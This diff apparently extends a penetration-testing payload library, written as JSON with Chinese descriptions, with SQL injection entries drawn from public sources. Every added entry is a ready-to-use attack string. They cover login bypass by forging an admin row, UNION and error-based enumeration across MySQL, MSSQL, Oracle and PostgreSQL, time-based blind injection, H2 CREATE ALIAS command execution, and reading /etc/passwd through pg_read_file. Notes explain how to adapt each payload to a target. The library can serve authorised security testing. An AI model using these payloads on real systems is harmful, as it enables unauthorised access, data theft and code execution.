@@ -553,6 +553,204 @@
       "vars": [],
       "risk": "attack",
       "source": "公开 WAF 绕过资料"
+    },
+    {
+      "id": "sqli-auth-union-row",
+      "title": "联合查询伪造管理员行",
+      "category": "认证绕过",
+      "code": "' UNION SELECT 1,'admin','21232f297a57a5a743894a0e4a801fc3'-- -",
+      "desc": "确认列数与回显位后，直接构造一条管理员记录完成登录；密码哈希仅为示例，需按目标字段格式调整。",
+      "tags": [
+        "sqli",
+        "union",
+        "login"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "sqli-auth-limit",
+      "title": "恒真条件限定首行",
+      "category": "认证绕过",
+      "code": "' OR 1=1 LIMIT 1-- -",
+      "desc": "恒真条件会命中全表，登录逻辑取多行时容易报错或跳转异常；LIMIT 1 保证只返回首行。",
+      "tags": [
+        "sqli",
+        "mysql",
+        "login"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "sqli-union-dbuser",
+      "title": "一次取库名用户与版本",
+      "category": "联合查询",
+      "code": "' UNION SELECT database(),user(),@@version-- -",
+      "desc": "单次请求同时取得当前库、连接用户与数据库版本，减少盲测请求数。",
+      "tags": [
+        "sqli",
+        "union",
+        "mysql"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "sqli-union-mssql-tables",
+      "title": "MSSQL 枚举用户表",
+      "category": "联合查询",
+      "code": "' UNION SELECT name,2,3 FROM sysobjects WHERE xtype='U'-- -",
+      "desc": "xtype='U' 表示用户表；需先确认回显列数并把数字替换成实际回显位。",
+      "tags": [
+        "sqli",
+        "mssql",
+        "union"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "sqli-union-oracle-version",
+      "title": "Oracle 联合查询取版本",
+      "category": "联合查询",
+      "code": "' UNION SELECT banner,NULL FROM v$version-- -",
+      "desc": "Oracle 联合查询必须带表名，v$version 可直接取版本横幅；列数不一致时补 NULL。",
+      "tags": [
+        "sqli",
+        "oracle",
+        "union"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "sqli-union-pgsql-context",
+      "title": "PostgreSQL 联合取上下文",
+      "category": "联合查询",
+      "code": "' UNION SELECT NULL::text,current_database(),current_user-- -",
+      "desc": "PostgreSQL 常用显式类型转换对齐列，便于把 NULL 与文本、数字混排。",
+      "tags": [
+        "sqli",
+        "pgsql",
+        "union"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "sqli-error-table",
+      "title": "报错注入取首个表名",
+      "category": "报错注入",
+      "code": "' AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT table_name FROM information_schema.tables WHERE table_schema=database() LIMIT 0,1),0x7e))-- -",
+      "desc": "报错直接回显第一个表名，比逐字符盲注快；MySQL 5.1 及以上适用。",
+      "tags": [
+        "sqli",
+        "error",
+        "mysql"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "sqli-time-if-substr",
+      "title": "IF 条件时间盲注",
+      "category": "盲注",
+      "code": "' AND IF(SUBSTRING(database(),1,1)=0x61,SLEEP(3),0)-- -",
+      "desc": "把布尔条件换成延时，页面完全无差异时仍可逐字符推断库名。",
+      "tags": [
+        "sqli",
+        "blind",
+        "time"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "sqli-time-heavy-query",
+      "title": "笛卡尔积延时",
+      "category": "盲注",
+      "code": "' AND (SELECT COUNT(*) FROM information_schema.columns A,information_schema.columns B,information_schema.columns C)>0-- -",
+      "desc": "无法使用 SLEEP 时的延时思路，表数量越多耗时越明显，可通过增减别名控制时长。",
+      "tags": [
+        "sqli",
+        "blind",
+        "time"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "sqli-h2-create-alias",
+      "title": "H2 数据库 CREATE ALIAS 执行",
+      "category": "堆叠与执行",
+      "code": "'; CREATE ALIAS EXEC AS 'void e(String c) throws Exception { Runtime.getRuntime().exec(c); }'; CALL EXEC('whoami')-- ",
+      "desc": "H2 内存库常见 RCE 路径，出现在 JDBC 参数可控或 Spring 测试环境暴露的场景。",
+      "tags": [
+        "sqli",
+        "h2",
+        "rce"
+      ],
+      "vars": [],
+      "risk": "danger",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "sqli-pg-read-file",
+      "title": "PostgreSQL 读取服务器文件",
+      "category": "文件读写",
+      "code": "' UNION SELECT pg_read_file('/etc/passwd',0,1000)-- -",
+      "desc": "需要超级用户或 pg_read_server_files 权限；读取结果直接出现在联合查询回显位。",
+      "tags": [
+        "sqli",
+        "pgsql",
+        "file"
+      ],
+      "vars": [],
+      "risk": "danger",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "sqli-load-data-local",
+      "title": "LOAD DATA LOCAL 读取客户端文件",
+      "category": "文件读写",
+      "code": "LOAD DATA LOCAL INFILE '{{file}}' INTO TABLE {{table}}",
+      "desc": "恶意 MySQL 服务端读取客户端文件，利用的是 JDBC 客户端对 LOAD DATA 的处理，不是服务端注入。",
+      "tags": [
+        "sqli",
+        "jdbc",
+        "client"
+      ],
+      "vars": [
+        "file",
+        "table"
+      ],
+      "risk": "attack",
+      "source": "HackTricks"
+    },
+    {
+      "id": "sqli-waf-hex",
+      "title": "十六进制字面量绕过",
+      "category": "绕过技巧",
+      "code": "' OR 0x61646d696e=0x61646d696e-- -",
+      "desc": "用十六进制字面量代替引号字符串，绕过对引号、字符串关键字的过滤。",
+      "tags": [
+        "sqli",
+        "waf",
+        "bypass"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
     }
   ]
 }
